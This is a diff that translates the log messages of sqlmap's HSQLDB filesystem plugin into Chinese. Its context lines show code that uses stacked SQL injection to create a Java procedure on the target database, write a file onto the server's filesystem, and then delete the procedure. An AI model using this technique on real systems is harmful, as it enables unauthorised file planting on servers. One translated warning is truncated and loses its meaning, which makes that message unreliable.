@@ -16,7 +16,7 @@ from plugins.generic.filesystem import Filesystem as GenericFilesystem
 
 class Filesystem(GenericFilesystem):
     def readFile(self, remoteFile):
-        errMsg = "on HSQLDB it is not possible to read files"
+        errMsg = "在 HSQLDB 上无法读取文件"
         raise SqlmapUnsupportedFeatureException(errMsg)
 
     @stackedmethod
@@ -24,7 +24,7 @@ class Filesystem(GenericFilesystem):
         func_name = randomStr()
         max_bytes = 1024 * 1024
 
-        debugMsg = "creating JLP procedure '%s'" % func_name
+        debugMsg = "正在创建 JLP 存储过程 '%s'" % func_name
         logger.debug(debugMsg)
 
         addFuncQuery = "CREATE PROCEDURE %s (IN paramString VARCHAR, IN paramArrayOfByte VARBINARY(%s)) " % (func_name, max_bytes)
@@ -37,24 +37,24 @@ class Filesystem(GenericFilesystem):
         fcEncodedStrLen = len(fcEncodedStr)
 
         if kb.injection.place == PLACE.GET and fcEncodedStrLen > 8000:
-            warnMsg = "as the injection is on a GET parameter and the file "
-            warnMsg += "to be written hexadecimal value is %d " % fcEncodedStrLen
-            warnMsg += "bytes, this might cause errors in the file "
-            warnMsg += "writing process"
+            warnMsg = "因为注入点在 GET 参数上，且该文件 "
+            warnMsg += "待写入的十六进制值为 %d " % fcEncodedStrLen
+            warnMsg += "字节，这可能导致文件 "
+            warnMsg += "写入过程"
             logger.warning(warnMsg)
 
-        debugMsg = "exporting the %s file content to file '%s'" % (fileType, remoteFile)
+        debugMsg = "正在将 %s 文件内容导出到文件 '%s'" % (fileType, remoteFile)
         logger.debug(debugMsg)
 
         # Reference: http://hsqldb.org/doc/guide/sqlroutines-chapt.html#src_jrt_procedures
         invokeQuery = "CALL %s('%s', CAST('%s' AS VARBINARY(%s)))" % (func_name, remoteFile, fcEncodedStr, max_bytes)
         inject.goStacked(invokeQuery)
 
-        logger.debug("cleaning up the database management system")
+        logger.debug("正在清理数据库管理系统")
 
         delQuery = "DELETE PROCEDURE %s" % func_name
         inject.goStacked(delQuery)
 
-        message = "the local file '%s' has been written on the back-end DBMS" % localFile
-        message += "file system ('%s')" % remoteFile
+        message = "本地文件 '%s' 已写入后端 DBMS" % localFile
+        message += "文件系统 ('%s')" % remoteFile
         logger.info(message)
